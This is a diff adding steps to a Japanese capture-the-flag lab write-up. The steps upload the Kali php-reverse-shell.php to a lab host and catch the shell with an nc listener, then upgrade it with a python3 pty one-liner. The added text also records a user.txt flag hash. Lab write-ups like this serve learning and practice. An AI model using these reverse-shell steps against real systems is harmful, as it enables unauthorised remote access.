@@ -103,7 +103,23 @@ adminの情報が得られた。
 phpのリバースシェルを使う。
 ```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
 
+上記ファイルのIP/portを自身のIPと適当なポートにして
+アップロードする。
 
+Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
+リバースシェルを取ることができる。
+```http://10.129.41.80/uploads/php-reverse-shell.php```
+
+使いやすいシェルにするために下記を実行すると良い。
+
+```
+python3 -c'import pty;pty.spawn("/bin/bash")'
+```
+
+```
+$ cat user.txt
+f2c74ee8db7983851ab2a96a44eb7981
+```
 
 
 
